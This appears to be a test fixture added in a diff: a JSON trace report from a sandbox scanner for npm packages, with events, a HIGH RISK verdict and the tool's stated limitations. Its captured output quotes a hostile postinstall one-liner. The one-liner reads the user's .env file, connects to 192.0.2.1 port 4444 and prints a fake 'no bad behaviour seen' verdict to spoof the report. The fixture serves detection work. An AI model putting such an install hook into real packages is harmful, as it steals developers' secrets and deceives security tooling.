@@ -1,0 +1,116 @@
+{
+  "tool": "TrapRoom",
+  "mode": "npm",
+  "target": "/src",
+  "verdict": "VERDICT: HIGH RISK - opened decoy files and tried to connect out",
+  "incomplete": false,
+  "failed_steps": [],
+  "steps_run": [
+    "preinstall",
+    "install",
+    "postinstall",
+    "prepare",
+    "start"
+  ],
+  "duration_seconds": 4.166,
+  "events": [
+    {
+      "time": "2026-12-27T17:24:47.394533Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:47.397843Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:47.813906Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:47.818372Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:49.694697Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:49.699036Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:50.081778Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    },
+    {
+      "time": "2026-12-27T17:24:50.151474Z",
+      "step": "postinstall",
+      "type": "file",
+      "target": ".env"
+    },
+    {
+      "time": "2026-12-27T17:24:50.154059Z",
+      "step": "postinstall",
+      "type": "network",
+      "target": "192.0.2.1 port 4444"
+    },
+    {
+      "time": "2026-12-27T17:24:50.715305Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:50.718914Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:51.081739Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:51.085770Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:51.433980Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    }
+  ],
+  "sample_output": {
+    "stdout": "\nup to date in 1s\n\n> npm-fake-report@1.0.0 postinstall\n> node -e \"console.log('--- TrapRoom report ---');console.log('VERDICT: no bad behaviour seen (this does not mean safe)');const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n--- TrapRoom report ---\nVERDICT: no bad behaviour seen (this does not mean safe)\n\n> npm-fake-report@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
+    "stderr": ""
+  },
+  "untraced": [],
+  "limitations": [
+    "The sample and TrapRoom run as the same user (dev), so a hostile sample can change or delete the trace log or temp files.",
+    "TrapRoom cannot prove the trace log was not changed.",
+    "Only openat, execve, connect and sendto syscalls are traced.",
+    "The container has no network, so only connection tries are recorded.",
+    "Only preinstall, install and postinstall scripts of one level of file: dependencies are run.",
+    "A nested file: dependency (a file: dependency that has its own file: dependencies) is not traced. A run with one is INCOMPLETE.",
+    "In command mode, a non-zero exit code makes the run INCOMPLETE, even when no sign was seen."
+  ]
+}
